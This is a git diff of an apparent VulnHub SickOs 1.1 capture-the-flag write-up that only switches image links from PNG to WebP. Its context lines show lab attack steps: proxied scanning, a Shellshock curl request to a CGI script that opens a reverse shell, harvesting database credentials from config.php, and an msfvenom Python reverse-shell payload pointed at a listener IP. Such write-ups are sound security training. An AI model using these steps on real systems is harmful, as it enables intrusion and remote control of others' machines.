@@ -32,7 +32,7 @@ Again as usual:
 sudo nmap -p- -sCV 192.168.11.140
 ```
 
-![Nmap Output](./img/vulnhub-sickos1.1/Nmap-output.png)
+![Nmap Output](./img/vulnhub-sickos1.1/Nmap-output.webp)
 
 From the scan result, I noticed that:
 
@@ -41,11 +41,11 @@ From the scan result, I noticed that:
 
 So I configured my browser to use `192.168.11.140:3128` as an HTTP proxy.
 
-![Proxy Configuration](./img/vulnhub-sickos1.1/proxy-config.png)
+![Proxy Configuration](./img/vulnhub-sickos1.1/proxy-config.webp)
 
 After configuring the proxy, I accessed the site.
 
-![SickOs: 1.1 Website](./img/vulnhub-sickos1.1/web.png)
+![SickOs: 1.1 Website](./img/vulnhub-sickos1.1/web.webp)
 
 The page itself did not reveal anything interesting, even after inspecting the source code.
 
@@ -61,7 +61,7 @@ dirsearch -u http://192.168.11.140 --proxy http://192.168.11.140:3128
 
 - -u → url.
 
-![Dirsearch Output](./img/vulnhub-sickos1.1/Dirsearch-output.png)
+![Dirsearch Output](./img/vulnhub-sickos1.1/Dirsearch-output.webp)
 
 I found `robots.txt`, so I retrieved it using [**curl**](https://www.kali.org/tools/curl/).
 
@@ -80,7 +80,7 @@ Dissalow: /wolfcms
 
 I navigated to `/wolfcms` :
 
-![SickOs: 1.1 Website - WolfCMS](./img/vulnhub-sickos1.1/web-wolfcms.png)
+![SickOs: 1.1 Website - WolfCMS](./img/vulnhub-sickos1.1/web-wolfcms.webp)
 
 This site was running **Wolf CMS**. I did some google search on Wolf CMS vulnerabilities, but I didn’t find anything useful.
 
@@ -94,7 +94,7 @@ I ran [**Nikto**](https://www.kali.org/tools/nikto/) on the target:
 nikto -h http://192.168.11.140 -useproxy http://192.168.11.140:3128
 ```
 
-![Nikto Output](./img/vulnhub-sickos1.1/Nikto-output.png)
+![Nikto Output](./img/vulnhub-sickos1.1/Nikto-output.webp)
 
 The result shows that the server might be vulnerable to [Shellshock (CVE-2014-6278)](https://nvd.nist.gov/vuln/detail/cve-2014-6278).
 
@@ -153,7 +153,7 @@ curl -v http://192.168.11.140/cgi-bin/status \
 - -H → Header.
 - () { :; }; → Shellshock function declaration.
 
-![Curl Reverse Shell Output](./img/vulnhub-sickos1.1/curl-rev-shell.png)
+![Curl Reverse Shell Output](./img/vulnhub-sickos1.1/curl-rev-shell.webp)
 
 After receiving a reverse shell, I made it interactive TTY.
 
@@ -220,7 +220,7 @@ Then I found the `config.php` .
 cat config.php
 ```
 
-![Database Credentials](./img/vulnhub-sickos1.1/db-creds.png)
+![Database Credentials](./img/vulnhub-sickos1.1/db-creds.webp)
 
 I got the database credentials.
 
@@ -243,7 +243,7 @@ use wolf;
 select * from user;
 ```
 
-![User Credentials](./img/vulnhub-sickos1.1/user-creds.png)
+![User Credentials](./img/vulnhub-sickos1.1/user-creds.webp)
 
 However, there was nothing useful here.
 
@@ -266,7 +266,7 @@ I then checked what sickos is allowed to run with `sudo`.
 sudo -l
 ```
 
-![sickos sudo Permission](./img/vulnhub-sickos1.1/sickos-sudo-l.png)
+![sickos sudo Permission](./img/vulnhub-sickos1.1/sickos-sudo-l.webp)
 
 **sickos** could run all commands as root. Therefore I escalated privileges by switching to `sudo`.
 
@@ -274,7 +274,7 @@ sudo -l
 sudo su
 ```
 
-![Switching to sudo](./img/vulnhub-sickos1.1/su-sudo.png)
+![Switching to sudo](./img/vulnhub-sickos1.1/su-sudo.webp)
 
 Then I navigated to `/root` and read the flag.
 
@@ -284,7 +284,7 @@ ls
 cat a0216ea4d51874464078c618298b1367.txt
 ```
 
-![Flag](./img/vulnhub-sickos1.1/flag-m1.png)
+![Flag](./img/vulnhub-sickos1.1/flag-m1.webp)
 
 Bomba! Settleee.
 
@@ -298,7 +298,7 @@ I generated Python reverse shell payload using [**Metasploit**](https://docs.met
 msfvenom -p cmd/unix/reverse_python LHOST=192.168.11.138 LPORT=4477
 ```
 
-![MSF Payload Output](./img/vulnhub-sickos1.1/msf-payload.png)
+![MSF Payload Output](./img/vulnhub-sickos1.1/msf-payload.webp)
 
 I copied the generated payload → “exec … )))”
 
@@ -316,7 +316,7 @@ echo *paste_here* > connect.py
 
 Then I became root.
 
-![Flag](./img/vulnhub-sickos1.1/flag-m2.png)
+![Flag](./img/vulnhub-sickos1.1/flag-m2.webp)
 
 Bomba! Settleee.
 
